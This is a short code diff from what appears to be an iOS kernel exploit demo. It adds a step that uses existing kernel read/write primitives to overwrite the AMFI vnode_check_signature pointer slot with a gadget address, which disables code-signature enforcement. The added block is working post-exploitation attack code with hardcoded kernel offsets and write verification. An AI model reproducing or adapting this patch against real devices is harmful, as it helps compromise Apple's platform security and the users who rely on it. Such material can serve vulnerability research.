@@ -153,6 +153,22 @@ void RemoteCallRun(void (^phase)(DemoPhase))
         DemoLog([NSString stringWithFormat:@"krw ready slide=%#llx base=%#llx",
             info.kernelSlide, info.kernelBase]);
 
+        // ---- AMFI vnode_check_signature patch (auth-rebase low-32 replacement) ----
+        uint64_t amfiSlot   = 0xfffffe0008129300ULL + info.kernelSlide;
+        uint64_t amfiGadget = 0xfffffe000849bc78ULL + info.kernelSlide;
+        uint64_t amfiOrig   = 0;
+        int amfiRead = krw_kreadbuf(amfiSlot, &amfiOrig, sizeof(amfiOrig));
+        DemoLog([NSString stringWithFormat:@"AMFI slot=%#llx gadget=%#llx read=%d orig=%#llx",
+                 amfiSlot, amfiGadget, amfiRead, amfiOrig]);
+        if (amfiRead == KRWStatusOK) {
+            uint64_t amfiNew = (amfiOrig & 0xffffffff00000000ULL) | (amfiGadget & 0xffffffffULL);
+            int amfiWrite = krw_kwrite64(amfiSlot, amfiNew);
+            uint64_t amfiCheck = 0;
+            krw_kreadbuf(amfiSlot, &amfiCheck, sizeof(amfiCheck));
+            DemoLog([NSString stringWithFormat:@"AMFI write=%d new=%#llx check=%#llx ok=%d",
+                     amfiWrite, amfiNew, amfiCheck, amfiCheck == amfiNew]);
+        }
+
         BOOL x1RemoteCall = target == RCDemoTargetDuo24A94425 ||
             target == RCDemoTargetX1Phone24A446;
         BOOL passed = x1RemoteCall ? RunDuo(report) :
